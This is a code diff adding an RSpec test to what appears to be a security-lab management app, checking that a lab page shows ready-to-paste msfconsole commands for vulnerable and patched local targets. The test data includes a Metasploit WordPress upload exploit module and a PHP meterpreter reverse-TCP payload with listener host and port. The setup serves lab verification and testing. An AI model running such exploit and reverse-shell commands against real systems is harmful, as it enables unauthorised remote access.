@@ -100,6 +100,31 @@ RSpec.describe "Labs" do
     expect(response.body).to include("HTTP 200")
   end
 
+  it "shows ready-to-paste commands for vulnerable and patched targets" do
+    lab = Lab.create!(lab_params[:lab].merge(
+      verification_module: "exploit/unix/webapp/wp_breeze_gravatar_upload",
+      verification_options_text: "PAYLOAD=php/meterpreter/reverse_tcp\nLHOST=169.254.1.2\nLPORT=4444"
+    ))
+    vulnerable = lab.lab_targets.create!(name: "Vulnerable", host: "127.0.0.1", port: 8081, purpose: "vulnerable")
+    lab.lab_targets.create!(name: "Patched", host: "127.0.0.1", port: 8082, purpose: "patched")
+    compose = instance_double(Labs::Compose, containers: [])
+    allow(Labs::Compose).to receive(:new).with(lab).and_return(compose)
+    allow(Labs::TargetHealth).to receive(:call).and_return(Labs::TargetHealth::Result.new(state: "reachable", detail: "HTTP 200"))
+
+    get lab_path(lab)
+
+    expect(response).to have_http_status(:ok)
+    expect(response.body).to include("Quick msfconsole verification")
+    expect(response.body).to include("use exploit/unix/webapp/wp_breeze_gravatar_upload")
+    expect(response.body).to include("set RHOSTS 127.0.0.1")
+    expect(response.body).to include("set RPORT #{vulnerable.port}")
+    expect(response.body).to include("set PAYLOAD php/meterpreter/reverse_tcp")
+    expect(response.body).to include("set RPORT 8082")
+    expect(response.body).to include("getuid")
+    expect(response.body).to include("sysinfo")
+    expect(response.body).to include('data-controller="clipboard"')
+  end
+
   it "requires explicit confirmation before replacing containers and volumes" do
     lab = Lab.create!(lab_params[:lab])
 
